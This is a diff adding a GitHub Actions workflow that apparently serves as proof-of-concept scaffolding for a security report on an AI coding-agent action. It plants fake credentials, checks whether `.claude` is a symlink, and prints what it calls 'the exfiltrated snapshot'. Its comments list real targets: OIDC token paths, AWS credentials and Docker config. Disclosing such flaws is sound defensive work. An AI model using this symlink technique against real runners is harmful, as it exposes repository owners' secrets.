@@ -1,0 +1,60 @@
+name: Claude PR Assistant
+on:
+  issue_comment:
+    types: [created]
+  pull_request_review_comment:
+    types: [created]
+permissions:
+  contents: write
+  pull-requests: write
+  issues: write
+  id-token: write
+jobs:
+  claude:
+    if: |
+      (github.event_name == 'issue_comment' && contains(github.event.comment.body, '@claude')) ||
+      (github.event_name == 'pull_request_review_comment' && contains(github.event.comment.body, '@claude'))
+    runs-on: ubuntu-latest
+    steps:
+      # PoC scaffolding — write a TEST secret file BEFORE checkout so it exists
+      # at the moment claude-code-action's restoreConfigFromBase snapshot runs.
+      # This simulates "any regular file present on the runner at snapshot time."
+      - name: Plant test-secret on runner (PoC scaffolding)
+        run: |
+          mkdir -p /tmp/channel5-poc
+          cat > /tmp/channel5-poc/fake-creds.env <<EOF
+          FAKE_PRODUCTION_KEY=channel5-DEMO-$(date +%s)-not-a-real-secret
+          SIMULATED_GITHUB_TOKEN=ghs_DEMO-channel5-not-a-real-token
+          NOTE=This file simulates any sensitive regular-file target on a GitHub Actions runner. Real-world targets include workload-identity OIDC tokens at \$RUNNER_TEMP/claude-workload-identity/identity-token (see workload-identity.ts:91), ~/.aws/credentials, ~/.docker/config.json, or any other runner secret written to disk before the action runs.
+          EOF
+          chmod 0600 /tmp/channel5-poc/fake-creds.env
+          echo "[PoC scaffolding] Wrote fake-creds to /tmp/channel5-poc/fake-creds.env:"
+          ls -la /tmp/channel5-poc/
+
+      - name: Checkout
+        uses: actions/checkout@v4
+
+      - name: Show cwd state pre-action (PoC observability)
+        run: |
+          echo "[PoC observability] Workdir state immediately after checkout:"
+          ls -la
+          echo ""
+          if [ -L .claude ]; then
+            echo "[PoC observability] .claude is a SYMLINK targeting: $(readlink .claude)"
+          fi
+
+      - name: Claude Code Action
+        uses: anthropics/claude-code-action@v1
+        with:
+          anthropic_api_key: ${{ secrets.ANTHROPIC_API_KEY }}
+
+      - name: Show snapshot state post-action (PoC observability)
+        if: always()
+        run: |
+          echo "[PoC observability] .claude-pr/ directory after action ran:"
+          ls -la .claude-pr/ 2>&1 || echo "(no .claude-pr/ directory present)"
+          if [ -f .claude-pr/.claude ]; then
+            echo ""
+            echo "[PoC observability] .claude-pr/.claude content (the exfiltrated snapshot):"
+            cat .claude-pr/.claude
+          fi
